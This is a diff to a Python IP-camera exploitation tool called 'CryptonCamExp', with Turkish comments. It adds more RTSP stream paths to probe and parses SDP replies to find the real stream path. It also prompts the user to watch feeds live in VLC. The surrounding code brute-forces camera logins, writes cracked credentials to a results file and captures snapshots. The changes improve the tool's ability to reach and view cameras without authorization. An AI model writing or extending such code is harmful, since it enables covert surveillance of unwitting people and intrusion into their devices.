@@ -32,6 +32,7 @@ import urllib.error
 import http.client
 import ssl
 import re
+from urllib.parse import urlparse
 
 CREDS_FILE = "crypton_cam_results.txt"
 
@@ -80,6 +81,9 @@ RTSP_STREAM_PATHS = [
     "/onvif1",                                                # ONVIF genel
     "/user=admin&password=&channel=1&stream=0.sdp",           # bazı DVR'lar
     "/1", "/stream1", "/live", "/", "/11",
+    "/stream", "/live1.sdp", "/media.sdp", "/ch0_0.h264",
+    "/h264_stream", "/rtsp", "/av0_0", "/live/0",
+    "/videoMain", "/videoSub", "/main", "/sub",
 ]
 
 # HTTP snapshot (tek kare görüntü) endpoint'leri
@@ -293,7 +297,7 @@ def build_rtsp_digest(user, pwd, realm, nonce, uri, method="DESCRIBE"):
 
 
 def rtsp_request(ip, port, method, uri_path, auth_header=None, timeout=3.0):
-    """RTSP isteği gönderir, başlıkları string olarak döndürür."""
+    """RTSP isteği gönderir, tam cevabı (SDP dahil) döndürür."""
     uri = f"rtsp://{ip}:{port}{uri_path}"
     req = (f"{method} {uri} RTSP/1.0\r\nCSeq: 1\r\n"
            f"User-Agent: CryptonCamExp/2.0\r\nAccept: application/sdp\r\n")
@@ -305,18 +309,50 @@ def rtsp_request(ip, port, method, uri_path, auth_header=None, timeout=3.0):
             s.settimeout(timeout)
             s.sendall(req.encode())
             data = b""
-            while b"\r\n\r\n" not in data:
-                chunk = s.recv(4096)
+            # Tam cevabı oku (başlıklar + SDP gövdesi) - gövde yoksa erken bitir
+            while True:
+                try:
+                    chunk = s.recv(4096)
+                except socket.timeout:
+                    break
                 if not chunk:
                     break
                 data += chunk
+                if b"\r\n\r\n" in data:
+                    head, body = data.split(b"\r\n\r\n", 1)
+                    m = re.search(rb"Content-Length:\s*(\d+)", head, re.I)
+                    if m:
+                        if len(body) >= int(m.group(1)):
+                            break
+                    elif len(body) >= 512 or b"RTSP/1.0 4" in head:
+                        # Content-Length yok (örn. 401) -> gövde bekleme
+                        break
         return data.decode(errors="replace")
     except (socket.timeout, OSError):
         return ""
 
 
+def extract_sdp_path(resp, base_path):
+    """DESCRIBE cevabındaki SDP'den gerçek akış yolunu (a=control) çeker."""
+    if not resp or "\r\n\r\n" not in resp:
+        return None
+    sdp = resp.split("\r\n\r\n", 1)[1]
+    controls = re.findall(r"a=control:\s*(\S+)", sdp)
+    if not controls:
+        return None
+    for c in controls:
+        if c.startswith("rtsp://"):
+            return urlparse(c).path or "/"
+    # "*" = taban yol; "trackID=0" gibi göreceli = taban + yol
+    if base_path not in (None, "", "/"):
+        base = base_path.rstrip("/")
+        return f"{base}/{controls[0]}" if controls[0] != "*" else base_path
+    return "/" if controls[0] == "*" else f"/{controls[0]}"
+
+
 def try_rtsp_creds(ip, user=None, pwd=None, timeout=3.0):
     """Verilen hesapla (None ise anonim) çalışan RTSP akış yolunu bulur.
+    200 dönen DESCRIBE cevabındaki SDP'den gerçek yolu (a=control) çıkarır.
     Döner: (yol, auth_tipi) veya None."""
     for path in RTSP_STREAM_PATHS:
         resp = rtsp_request(ip, RTSP_PORT, "DESCRIBE", path)
@@ -324,7 +360,8 @@ def try_rtsp_creds(ip, user=None, pwd=None, timeout=3.0):
             continue
         status = resp.splitlines()[0] if resp else ""
         if status.startswith("RTSP/1.0 200"):
-            return (path, "none")
+            real = extract_sdp_path(resp, path) or path
+            return (real, "none")
         m = re.search(r"WWW-Authenticate:\s*(Basic|Digest)\s*([^\r\n]*)",
                       resp, re.I)
         if not m or not user:
@@ -344,7 +381,8 @@ def try_rtsp_creds(ip, user=None, pwd=None, timeout=3.0):
                              auth_header=authh)
         if resp2.splitlines() and resp2.splitlines()[0].startswith(
                 "RTSP/1.0 200"):
-            return (path, m.group(1).lower())
+            real = extract_sdp_path(resp2, path) or path
+            return (real, m.group(1).lower())
     return None
 
 
@@ -976,6 +1014,11 @@ class CryptonCamExp:
             self.add_result(ip, RTSP_PORT, brand, "📸 Görüntü alındı!")
             self._report_cred(ip, RTSP_PORT, f"SNAPSHOT (RTSP): {snap}")
             self._show_snapshot(snap)
+        else:
+            hint = "" if shutil.which("ffmpeg") else \
+                " (ffmpeg kurulu değil: sudo apt install ffmpeg)"
+            self.log(f"ℹ {ip} akış hazır — foto çekilemedi{hint}. "
+                     f"'▶ Canlı İzle (VLC)' ile izleyebilirsin.")
 
     def _brute_force(self, ip, port, https):
         """Bulgu: (user, pwd) tuple veya None döndürür."""
@@ -1063,9 +1106,11 @@ class CryptonCamExp:
             self.add_result(ip, port, brand, "📸 Görüntü alındı!")
             self._report_cred(ip, port, f"SNAPSHOT ({method}): {snap}")
             self._show_snapshot(snap)
-        elif creds:
-            self.log(f"ℹ {ip} görüntü alınamadı (HTTP/RTSP snapshot cevap "
-                     f"vermedi).")
+        elif rtsp_path or creds:
+            hint = "" if shutil.which("ffmpeg") else \
+                " (ffmpeg kurulu değil: sudo apt install ffmpeg)"
+            self.log(f"ℹ {ip} akış erişilebilir ama foto çekilemedi{hint}. "
+                     f"'▶ Canlı İzle (VLC)' ile izleyebilirsin.")
 
     def _show_snapshot(self, path):
         """Alınan görüntüyü harici görüntüleyici ile aç."""
